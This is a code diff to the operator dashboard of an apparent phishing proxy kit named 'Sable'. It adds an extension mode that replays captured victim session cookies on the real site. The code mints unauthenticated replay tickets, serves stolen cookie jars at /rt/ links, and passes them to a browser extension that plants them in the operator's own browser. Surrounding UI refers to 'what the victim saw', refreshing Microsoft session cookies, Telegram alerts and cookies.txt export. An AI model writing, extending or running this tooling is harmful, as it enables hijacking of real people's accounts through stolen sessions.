@@ -28,6 +28,7 @@ const { SessionBrowserManager } = require('../src/main/sessionbrowser');
 const { domainHealth } = require('../src/main/health');
 const domainOps = require('../src/main/domain-ops');
 const { sessionWarnings, indicatorsFor } = require('../src/main/session-indicators');
+const { chromeCookie } = require('../src/main/proxy/cookies');
 const { sendTelegram } = require('../src/main/notify');
 const Database = require('better-sqlite3');
 const { dataRoot, dataDir, certDir } = require('../src/main/paths');
@@ -121,13 +122,56 @@ const SB_MODE_KEY = 'sbMode';
 function sbMode() {
   let v = '';
   try { v = engine.db.getMeta(SB_MODE_KEY) || ''; } catch (err) { v = ''; }
-  if (v !== 'origin' && v !== 'proxy') v = process.env.SABLE_SB_MODE === 'origin' ? 'origin' : 'proxy';
+  if (v !== 'origin' && v !== 'proxy' && v !== 'ext') v = process.env.SABLE_SB_MODE === 'origin' ? 'origin' : 'proxy';
   return v;
 }
 function setSbMode(v) {
-  const mode = v === 'origin' ? 'origin' : 'proxy';
+  const mode = v === 'origin' || v === 'ext' ? v : 'proxy';
   try { engine.db.setMeta(SB_MODE_KEY, mode); } catch (err) { /* best effort */ }
   return mode;
+}
+
+// --------------------------------------------------------------- replay tickets
+//
+// A replay ticket is how the browser extension gets a jar without ever holding
+// admin credentials on the wire: the dashboard (or the operator) mints one, the
+// extension redeems it for placements. Tokens are opaque, single-purpose and
+// short-lived, and `/rt/` sits outside the admin password for that reason.
+const replayTickets = new Map(); // token -> { id, at }
+const RT_TTL_MS = 15 * 60 * 1000;
+
+function mintReplayTicket(sessionId) {
+  const token = crypto.randomBytes(16).toString('hex');
+  replayTickets.set(token, { id: sessionId, at: Date.now() });
+  for (const [k, v] of replayTickets) if (Date.now() - v.at > RT_TTL_MS) replayTickets.delete(k);
+  return token;
+}
+
+function takeReplayTicket(token) {
+  const t = replayTickets.get(token);
+  if (!t) return '';
+  if (Date.now() - t.at > RT_TTL_MS) { replayTickets.delete(token); return ''; }
+  return t.id;
+}
+
+// Extension id used by /rt pages and by the dashboard's "Live" action.
+function extIdOf() {
+  try { return engine.db.getMeta('extId') || ''; } catch (err) { return ''; }
+}
+
+// What the extension replays. `chromeCookie` drops the placement shape (domain
+// or url) into the extension's own API terms; the ticket carries the real
+// navigation URL so the extension never has to guess one.
+function replayPlan(sessionId) {
+  const ctx = engine.buildOriginContext(sessionId);
+  const cookies = ctx.cookies.map(chromeCookie).filter(Boolean);
+  if (!cookies.length) throw new Error('jar has no plantable cookie');
+  // Marking the row here keeps the same bookkeeping the isolated browser does:
+  // a replay row, quiet Telegram, and the operator's own ordering.
+  engine.replayedSessions.add(sessionId);
+  engine.replayAt.set(sessionId, Date.now());
+  try { engine.db.setMeta('replay:' + sessionId, String(Date.now())); } catch (err) { /* */ }
+  return { url: ctx.url, host: ctx.host, cookies };
 }
 
 engine.on('log', (e) => {
@@ -636,9 +680,12 @@ function page() {
     adminUser: ADMIN_USER,
     adminSource: ADMIN_PASS_SRC,
     paused: !!engine.pauseReport().paused,
-    // Where a replay opens by default: our wrapper, or the real site. Persisted
-    // so the choice survives a restart; `?mode=` still overrides per call.
+    // Where a replay opens by default: our wrapper, the real site in the
+    // isolated browser, or the real site in the operator's own browser through
+    // the extension. Persisted; `?mode=` still overrides per call.
     sbMode: sbMode(),
+    extId: extIdOf(),
+    replayTtlMin: Math.round(RT_TTL_MS / 60000),
     startedAt: STARTED_AT,
     domainExpiry: setup.domainExpiry || null,
     domainExpiryDays: daysUntil(setup.domainExpiry),
@@ -980,9 +1027,10 @@ body{-webkit-tap-highlight-color:transparent}
       <button class="iconbtn" id="menuBtn" title="Menu"><span class="ic"></span></button>
       <div><h1 id="viewTitle">Overview</h1><div class="sub" id="viewSub"></div></div>
       <div class="spacer"></div>
-      <div class="modebtn" id="modeBtn" title="Where a replayed session opens: our wrapper (what the victim saw) or the real site (native, no proxy)">
+      <div class="modebtn" id="modeBtn" title="Where a replayed session opens: our wrapper (what the victim saw), the real site in an isolated browser, or the real site in your own browser through the extension">
         <button data-mode="proxy">Wrapper</button>
         <button data-mode="origin">Real site</button>
+        <button data-mode="ext">Extension</button>
       </div>
       <label class="searchbox"><span class="ic" id="searchIc"></span><input id="globalSearch" placeholder="Search user, host, IP, id…"><span class="kbd">⌘K</span></label>
       <button class="iconbtn" id="pauseBtn" title="Pause auto-refresh"><span class="ic"></span></button>
@@ -1438,7 +1486,7 @@ body{-webkit-tap-highlight-color:transparent}
       '<td class="dim mono tnum">' + ageSpan(seenOf(s)) + '</td>' +
       '<td><div class="actions">' +
         (opts.group && opts.group.items.length > 1 ? '<button class="btn ghost sm" data-expand="' + escx(opts.group.key) + '" title="' + opts.group.items.length + ' sessions in this capture">' + (S.expand.has(opts.group.key) ? '▾' : '▸') + ' ' + opts.group.items.length + '</button>' : '') +
-        '<button class="btn sm" data-live="' + escx(s.id) + '" title="' + (BOOT.sbMode === 'origin' ? 'Open the real site in an isolated browser' : 'Open a replayed tab on the wrapper') + '">' + ic('external', 13) + '<span class="lbl">' + (BOOT.sbMode === 'origin' ? 'Real' : 'Live') + '</span></button>' +
+        '<button class="btn sm" data-live="' + escx(s.id) + '" title="' + (BOOT.sbMode === 'proxy' ? 'Open a replayed tab on the wrapper' : 'Replay the real site') + '">' + ic('external', 13) + '<span class="lbl">' + (BOOT.sbMode === 'proxy' ? 'Live' : 'Real') + '</span></button>' +
         '<button class="btn ' + (BOOT.sbMode === 'origin' ? 'ghost ' : '') + 'sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser replaying the wrapper - what the victim saw">' + ic('window', 13) + '<span class="lbl">Browser</span></button>' +
         '<button class="btn ' + (BOOT.sbMode === 'origin' ? '' : 'ghost ') + 'sm" data-sb-origin="' + escx(s.id) + '" title="Open in an isolated browser on the REAL site - no proxy, native compose/send">' + ic('external', 13) + '<span class="lbl">Real</span></button>' +
         '<button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td></tr>';
@@ -1837,7 +1885,7 @@ body{-webkit-tap-highlight-color:transparent}
     }
     $('#drawerBody').innerHTML = tabsHtml + '<div style="margin-top:16px">' + body + '</div>';
     $('#drawerFoot').innerHTML =
-      '<button class="btn" data-live="' + escx(d.id) + '">' + ic('external', 14) + (BOOT.sbMode === 'origin' ? 'Open on the real site' : 'Open live session') + '</button>' +
+      '<button class="btn" data-live="' + escx(d.id) + '">' + ic('external', 14) + (BOOT.sbMode === 'proxy' ? 'Open live session' : 'Replay on the real site') + '</button>' +
       '<button class="btn ghost" data-copy-live="' + escx(d.id) + '" title="Copy the injector link and paste it in the browser container you want">' + ic('copy', 14) + 'Copy live link</button>' +
       '<button class="btn ghost" data-refresh="' + escx(d.id) + '" title="Hit the app from the server so Microsoft re-issues the session cookies (keeps the capture alive)">' + ic('clock', 14) + 'Refresh cookies</button>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=cookies.txt"><span class="ic">' + ic('download', 14) + '</span>cookies.txt</a>' +
@@ -2404,11 +2452,11 @@ body{-webkit-tap-highlight-color:transparent}
     } catch (e) { toast('Token exchange failed', 'bad', e.message); }
   }
   async function openLive(id) {
-    // An 'origin' mode means the operator wants the real site, and a browser tab
-    // cannot receive a jar: an injector page can only set cookies on our own
-    // host, so a plain tab always lands on the wrapper. In origin mode the live
-    // action opens the isolated browser on the real site instead.
+    // A browser tab can never carry a jar: an injector page can only set cookies
+    // on our own host, so a plain tab always lands on the wrapper. Both real-site
+    // modes therefore hand off to something that CAN set them.
     if (BOOT.sbMode === 'origin') return openBrowser(id, 'origin');
+    if (BOOT.sbMode === 'ext') return replayViaExtension(id);
     // One synchronous GET: it mints the link, sets the jar and 302s the new tab
     // into the injector. Doing it in one click-gesture navigation means popup
     // blockers keep the tab (the old await-then-open lost the gesture and the
@@ -2422,6 +2470,21 @@ body{-webkit-tap-highlight-color:transparent}
     setTimeout(function () { refreshSessions().then(function () { lastSig = ''; render(true); }); }, 1200);
   }
   async function copyLive(id) {
+    // In extension mode a copied link is the /rt page: any browser that has the
+    // extension opens it, hands the jar over and navigates. In the other modes it
+    // is the injector, which only works on our own host.
+    if (BOOT.sbMode === 'ext') {
+      try {
+        var t = await api('/api/replay-ticket/' + encodeURIComponent(id), { method: 'POST' });
+        if (!t.ticket) throw new Error(t.error || 'no ticket');
+        var link = location.origin + t.link;
+        var c = copy(link, 'Replay link copied');
+        toast(c ? 'Paste it in the browser with the extension' : 'Clipboard blocked - copy from the box',
+          c ? 'ok' : 'warn', (t.url || '') + ' - ' + (BOOT.replayTtlMin || 15) + ' min');
+        await refreshSessions(); lastSig = ''; render(true);
+      } catch (e) { toast('Copy replay link failed', 'bad', e.message); }
+      return;
+    }
     try {
       // The minted URL is the injector itself (single-use, ~10 min). Pasting it
       // in a container tab plants the jar there and carries no dashboard
@@ -2453,12 +2516,43 @@ body{-webkit-tap-highlight-color:transparent}
       paintMode();
       lastSig = '';
       render(true);
-      toast('Replay opens on ' + (r.mode === 'origin' ? 'the real site' : 'the wrapper'), 'ok');
+      toast('Replay opens on ' + (r.mode === 'proxy' ? 'the wrapper' : (r.mode === 'ext' ? 'the real site, in your browser' : 'the real site, isolated')), 'ok');
     } catch (e) { toast('Could not switch replay target', 'bad', e.message); }
   }
 
-  function paintMode() {
-    $$('#modeBtn button').forEach(function (b) { b.classList.toggle('on', b.dataset.mode === (BOOT.sbMode || 'proxy')); });
+  function paintMode() {    $$('#modeBtn button').forEach(function (b) { b.classList.toggle('on', b.dataset.mode === (BOOT.sbMode || 'proxy')); });
+  }
+
+  // Hand the jar to the extension: it plants the cookies in the operator's own
+  // browser and opens the app there - no noVNC, no second browser profile, and
+  // the operator's own session (MSAL, service workers, extensions) comes along.
+  async function replayViaExtension(id, ticket) {
+    if (!BOOT.extId) {
+      toast('No extension paired', 'warn', 'open the dashboard once with ?ext=<extension id>');
+      return openBrowser(id, 'origin');
+    }
+    if (!(window.chrome && chrome.runtime && chrome.runtime.id)) {
+      toast('Sable Replay extension not installed', 'warn', 'opening the isolated browser instead');
+      return openBrowser(id, 'origin');
+    }
+    try {
+      var t = ticket;
+      if (!t) {
+        var r = await api('/api/replay-ticket/' + encodeURIComponent(id), { method: 'POST' });
+        if (!r.ticket) throw new Error(r.error || 'no ticket');
+        t = r.ticket;
+      }
+      var res = await new Promise(function (resolve) {
+        chrome.runtime.sendMessage(BOOT.extId, { type: 'sable-replay', ticket: t, api: location.origin },
+          function (x) { resolve(x || { ok: false, error: chrome.runtime.lastError && chrome.runtime.lastError.message }); });
+      });
+      if (!res || !res.ok) throw new Error((res && res.error) || 'extension refused');
+      toast('Replayed in your browser', 'ok', res.planted + ' cookie(s)' + (res.failed.length ? ', ' + res.failed.length + ' failed' : ''));
+      refreshSessions().then(function () { lastSig = ''; render(true); });
+    } catch (e) {
+      toast('Extension replay failed', 'bad', e.message);
+      return openBrowser(id, 'origin');
+    }
   }
 
   async function openBrowser(id, mode) {
@@ -2865,7 +2959,7 @@ const admin = http.createServer(async (req, res) => {
     req.on('end', () => { try { resolve(JSON.parse(Buffer.concat(c).toString() || '{}')); } catch (e) { resolve({}); } });
   });
 
-  if (ADMIN_PASS && u.pathname !== '/healthz') {
+  if (ADMIN_PASS && u.pathname !== '/healthz' && !u.pathname.startsWith('/rt/')) {
     const ip = loginIp(req);
     const expect = 'Basic ' + Buffer.from(`${ADMIN_USER}:${ADMIN_PASS}`).toString('base64');
     // A CORRECT password always passes, even while the IP is parked. After a
@@ -2933,6 +3027,33 @@ const admin = http.createServer(async (req, res) => {
   }
 
   if (u.pathname === '/healthz') return send(200, 'text/plain', 'ok');
+
+  // One-time extension pairing: visiting the dashboard with ?ext=<id> stores it
+  // so "Live" can hand the jar straight to the browser extension.
+  const extParam = u.searchParams.get('ext');
+  if (extParam && /^[a-p]{32}$/.test(extParam)) {
+    try { engine.db.setMeta('extId', extParam); } catch (err) { /* */ }
+    console.log(`${ts()} [admin] extension paired ${extParam}`);
+  }
+
+  // ------------------------------------------------------------- replay tickets
+  // Outside the admin password on purpose: the token IS the authorisation, and
+  // it only ever yields the one session's placements.
+  if (u.pathname.startsWith('/rt/')) {
+    const raw = decodeURIComponent(u.pathname.slice('/rt/'.length));
+    const asJson = raw.endsWith('.json');
+    const token = asJson ? raw.slice(0, -5) : raw;
+    const sessionId = takeReplayTicket(token);
+    if (!sessionId) return send(410, 'text/html; charset=utf-8', replayPageHtml(token, 'This replay link expired - open the session in Sable again.', null, extIdOf()));
+    try {
+      const plan = replayPlan(sessionId);
+      console.log(`${ts()} [replay] ${sessionId} -> ${plan.url} (${plan.cookies.length} cookies)`);
+      if (asJson) return json(plan);
+      return send(200, 'text/html; charset=utf-8', replayPageHtml(token, '', plan, extIdOf()));
+    } catch (err) {
+      return send(409, 'text/html; charset=utf-8', replayPageHtml(token, err.message, null, extIdOf()));
+    }
+  }
 
   // ------------------------------------------------------------- JSON API
   if (u.pathname === '/api/status.json') return json({ status: engine.status(), domainExpiry: setup.domainExpiry || null, startedAt: STARTED_AT });
@@ -3267,6 +3388,17 @@ const admin = http.createServer(async (req, res) => {
     console.log(`${ts()} [admin] replay default -> ${mode}`);
     return json({ mode });
   }
+  // A ticket is what the extension redeems. Minted here so the extension never
+  // needs the admin password: the token is the authorisation.
+  if (u.pathname.startsWith('/api/replay-ticket/')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/replay-ticket/'.length));
+    try {
+      const ctx = engine.buildOriginContext(id);
+      const ticket = mintReplayTicket(id);
+      console.log(`${ts()} [admin] replay ticket ${id} (${ctx.cookies.length} cookies)`);
+      return json({ ticket, link: `/rt/${ticket}`, url: ctx.url });
+    } catch (err) { return json({ error: err.message }, 409); }
+  }
   if (u.pathname === '/api/session-browsers.json') return json(sb.list());
   if (u.pathname.startsWith('/api/session-browser/')) {
     const rest = u.pathname.slice('/api/session-browser/'.length);
@@ -3338,6 +3470,52 @@ function sbViewer(id) {
   return '<!doctype html><meta charset="utf-8"><title>Session browser</title>'
     + '<style>html,body{margin:0;height:100%;background:#0b0d12}iframe{border:0;width:100%;height:100%}</style>'
     + `<iframe src="/novnc/vnc_lite.html?path=${pathParam}&autoconnect=1&resize=scale&reconnect=1&reconnect_delay=1500&show_dot=1"></iframe>`;
+}
+
+// The page a pasted replay link opens. It only carries the token; the extension
+// does the work. Served at /rt/<token> so a link is shareable to any browser
+// that has the extension installed.
+function replayPageHtml(token, error, info, extId) {
+  const target = info ? escapeHtml(String(info.url || '')) : '';
+  const count = info ? info.cookies.length : 0;
+  const boot = JSON.stringify({ token, extId: extId || '' }).replace(/</g, '\\u003c');
+  const body = error
+    ? `<p class="bad">${escapeHtml(error)}</p>`
+    : `<p id="st">Handing ${count} cookie(s) to the extension…</p>
+       <p class="dim">${target}</p>`;
+  return `<!doctype html><meta charset="utf-8"><title>Sable replay</title>
+<style>
+ body{margin:0;min-height:100vh;display:grid;place-items:center;background:#14161c;color:#e8eaf0;font:14px system-ui,sans-serif}
+ .box{max-width:520px;padding:28px;text-align:center}
+ .dim{color:#9aa2b1;font-size:12px;word-break:break-all}
+ .bad{color:#f78b8b} .ok{color:#6ee7a8}
+</style>
+<div class="box">${body}</div>
+<script>
+(function () {
+  var b = ${boot};
+  var st = document.getElementById('st');
+  function say(t, c) { if (st) { st.textContent = t; st.className = c || ''; } }
+  if (!b.token) return;
+  if (!b.extId) { say('No extension paired - open the dashboard once with ?ext=<extension id>.', 'bad'); return; }
+  if (!(window.chrome && chrome.runtime && chrome.runtime.id)) { say('The Sable Replay extension is not installed in this browser.', 'bad'); return; }
+  var done = false;
+  var timer = setTimeout(function () { if (!done) say('No answer from the extension - is it enabled?', 'bad'); }, 4000);
+  try {
+    chrome.runtime.sendMessage(b.extId, { type: 'sable-replay', ticket: b.token, api: location.origin }, function (r) {
+      if (chrome.runtime.lastError) { clearTimeout(timer); return say(chrome.runtime.lastError.message, 'bad'); }
+      clearTimeout(timer);
+      if (!r || !r.ok) return say((r && r.error) || 'replay failed', 'bad');
+      done = true;
+      say('Planted ' + r.planted + ' cookie(s) in the real site' + (r.failed.length ? ', ' + r.failed.length + ' failed' : ''), 'ok');
+    });
+  } catch (err) { say(String(err.message || err), 'bad'); }
+})();
+</script>`;
+}
+
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
 }
 
 // RFB <-> operator websocket for a session. The WS payload is the raw RFB byte
